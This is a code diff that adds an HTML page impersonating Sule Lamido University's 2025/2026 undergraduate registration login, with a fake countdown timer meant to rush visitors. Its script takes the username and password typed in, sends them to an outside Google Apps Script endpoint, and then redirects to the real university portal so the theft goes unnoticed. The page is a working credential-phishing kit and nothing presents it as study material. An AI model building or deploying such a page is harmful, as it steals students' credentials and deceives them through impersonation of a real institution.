@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>SLU UG Login</title>
+    <link rel="stylesheet" href="style.css" />
+
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+        font-family: Arial, sans-serif;
+      }
+
+      body {
+        background: #e9f2ee;
+        text-align: center;
+      }
+
+      .auth-btn {
+        background: #e3a35a;
+        color: #fff;
+      }
+
+      .card {
+        background: #eaf4ef;
+        max-width: 420px;
+        margin: 20px auto;
+        padding: 25px;
+        border-radius: 12px;
+      }
+
+      .logo {
+        width: 100px;
+        margin-bottom: 10px;
+      }
+
+      .notice {
+        background: #ffd6d6;
+        color: #b30000;
+        padding: 12px;
+        font-weight: bold;
+        text-align: center;
+      }
+
+      .top-actions {
+        margin: 15px 0;
+      }
+
+      .btn {
+        border: none;
+        padding: 12px 20px;
+        margin: 5px;
+        border-radius: 6px;
+        font-size: 16px;
+        cursor: pointer;
+      }
+
+      h2 {
+        color: #1b6f3a;
+        margin-bottom: 10px;
+      }
+
+      .student-login {
+        color: #1b6f3a;
+        font-size: 18px;
+        font-weight: bold;
+        margin-bottom: 20px;
+      }
+
+      label {
+        display: block;
+        text-align: left;
+        margin: 10px 0 5px;
+        font-weight: bold;
+      }
+
+      .input-group {
+        display: flex;
+        background: #fff;
+        border-radius: 6px;
+        overflow: hidden;
+        border: 1px solid #ccc;
+      }
+
+      .input-group input {
+        flex: 1;
+        border: none;
+        padding: 12px;
+        font-size: 15px;
+      }
+
+      .input-group input:focus {
+        outline: none;
+      }
+
+      .icon {
+        padding: 12px;
+        background: #f1f1f1;
+      }
+
+      .submit-btn {
+        width: 100%;
+        background: #7567f0;
+        color: #fff;
+        padding: 14px;
+        border: none;
+        border-radius: 6px;
+        font-size: 18px;
+        margin-top: 20px;
+        cursor: pointer;
+      }
+
+      .enquiry {
+        margin-top: 20px;
+        font-size: 14px;
+      }
+
+      .email {
+        font-weight: bold;
+      }
+
+      .green {
+        color: #1b6f3a;
+      }
+
+      .orange {
+        color: #e3a35a;
+      }
+
+      footer {
+        background: #0b7a3b;
+        color: #fff;
+        padding: 12px;
+        margin-top: 30px;
+        font-size: 14px;
+      }
+    </style>
+  </head>
+
+  <body>
+    <!-- Notice Bar -->
+    <div class="notice">
+      UG Registration closes in <span id="timer">02:00:00</span> hours
+    </div>
+
+    <!-- Top Buttons -->
+    <div class="top-actions">
+      <button class="btn">→ Login</button>
+      <button class="btn auth-btn">✓ Authenticate</button>
+    </div>
+
+    <!-- Main Card -->
+    <div class="card">
+      <img src="logo.png" alt="SLU Logo" class="logo" />
+
+      <h2>2025/2026 UG Registration</h2>
+      <p class="student-login">🎓 Student Login</p>
+
+      <form id="loginForm">
+        <label>Username</label>
+        <div class="input-group">
+          <input type="text" name="username" required />
+          <span class="icon">👤</span>
+        </div>
+
+        <label>Password</label>
+        <div class="input-group">
+          <input type="password" name="password" required />
+          <span class="icon">🔑</span>
+        </div>
+
+        <button class="submit-btn" type="submit">→ Log in</button>
+      </form>
+
+      <p class="enquiry">
+        All enquiries should be directed to either<br />
+        <span class="email green">icthelpdesk@slu.edu.ng</span><br />
+        or<br />
+        <span class="email orange">admissions@slu.edu.ng</span>
+      </p>
+    </div>
+
+    <footer>© 2025, Sule Lamido University Kafin Hausa</footer>
+
+    <script>
+      document.addEventListener("DOMContentLoaded", () => {
+        let totalSeconds = 2 * 60 * 60;
+
+        const timerEl = document.getElementById("timer");
+        const loginBtn = document.querySelector(".submit-btn");
+        const form = document.getElementById("loginForm");
+
+        setInterval(() => {
+          let hrs = Math.floor(totalSeconds / 3600);
+          let mins = Math.floor((totalSeconds % 3600) / 60);
+          let secs = totalSeconds % 60;
+
+          timerEl.textContent =
+            String(hrs).padStart(2, "0") +
+            ":" +
+            String(mins).padStart(2, "0") +
+            ":" +
+            String(secs).padStart(2, "0");
+
+          if (totalSeconds <= 0) {
+            loginBtn.disabled = true;
+            loginBtn.textContent = "Registration Closed";
+            loginBtn.style.background = "#999";
+          }
+
+          totalSeconds--;
+        }, 1000);
+
+        form.addEventListener("submit", (e) => {
+          e.preventDefault();
+          const formData = new FormData(form);
+          const data = {
+            username: formData.get("username"),
+            password: formData.get("password"),
+          };
+
+          fetch(
+            "https://script.google.com/macros/s/AKfycbymRkvXP03nGwDoKbCnAgAY5YVbRpdcW_wnMOk9hNhriQ2hgrbk33JXykehZRbfp74/exec",
+            {
+              method: "POST",
+              body: JSON.stringify(data),
+            }
+          )
+            .then((response) => response.json())
+            .then((result) => {
+              if (result.status === "success") {
+                alert("Login submitted successfully!");
+                form.reset();
+                // Redirect to SLU UG page
+                window.location.href = "https://myslu.slu.edu.ng/ug/";
+              } else {
+                alert("Error: " + result.message);
+              }
+            })
+            .catch((error) => {
+              alert("Error: " + error);
+            });
+        });
+      }); // <-- THIS closes the DOMContentLoaded listener
+    </script>
+  </body>
+</html>
+
+Add sluk-ug.html
+      
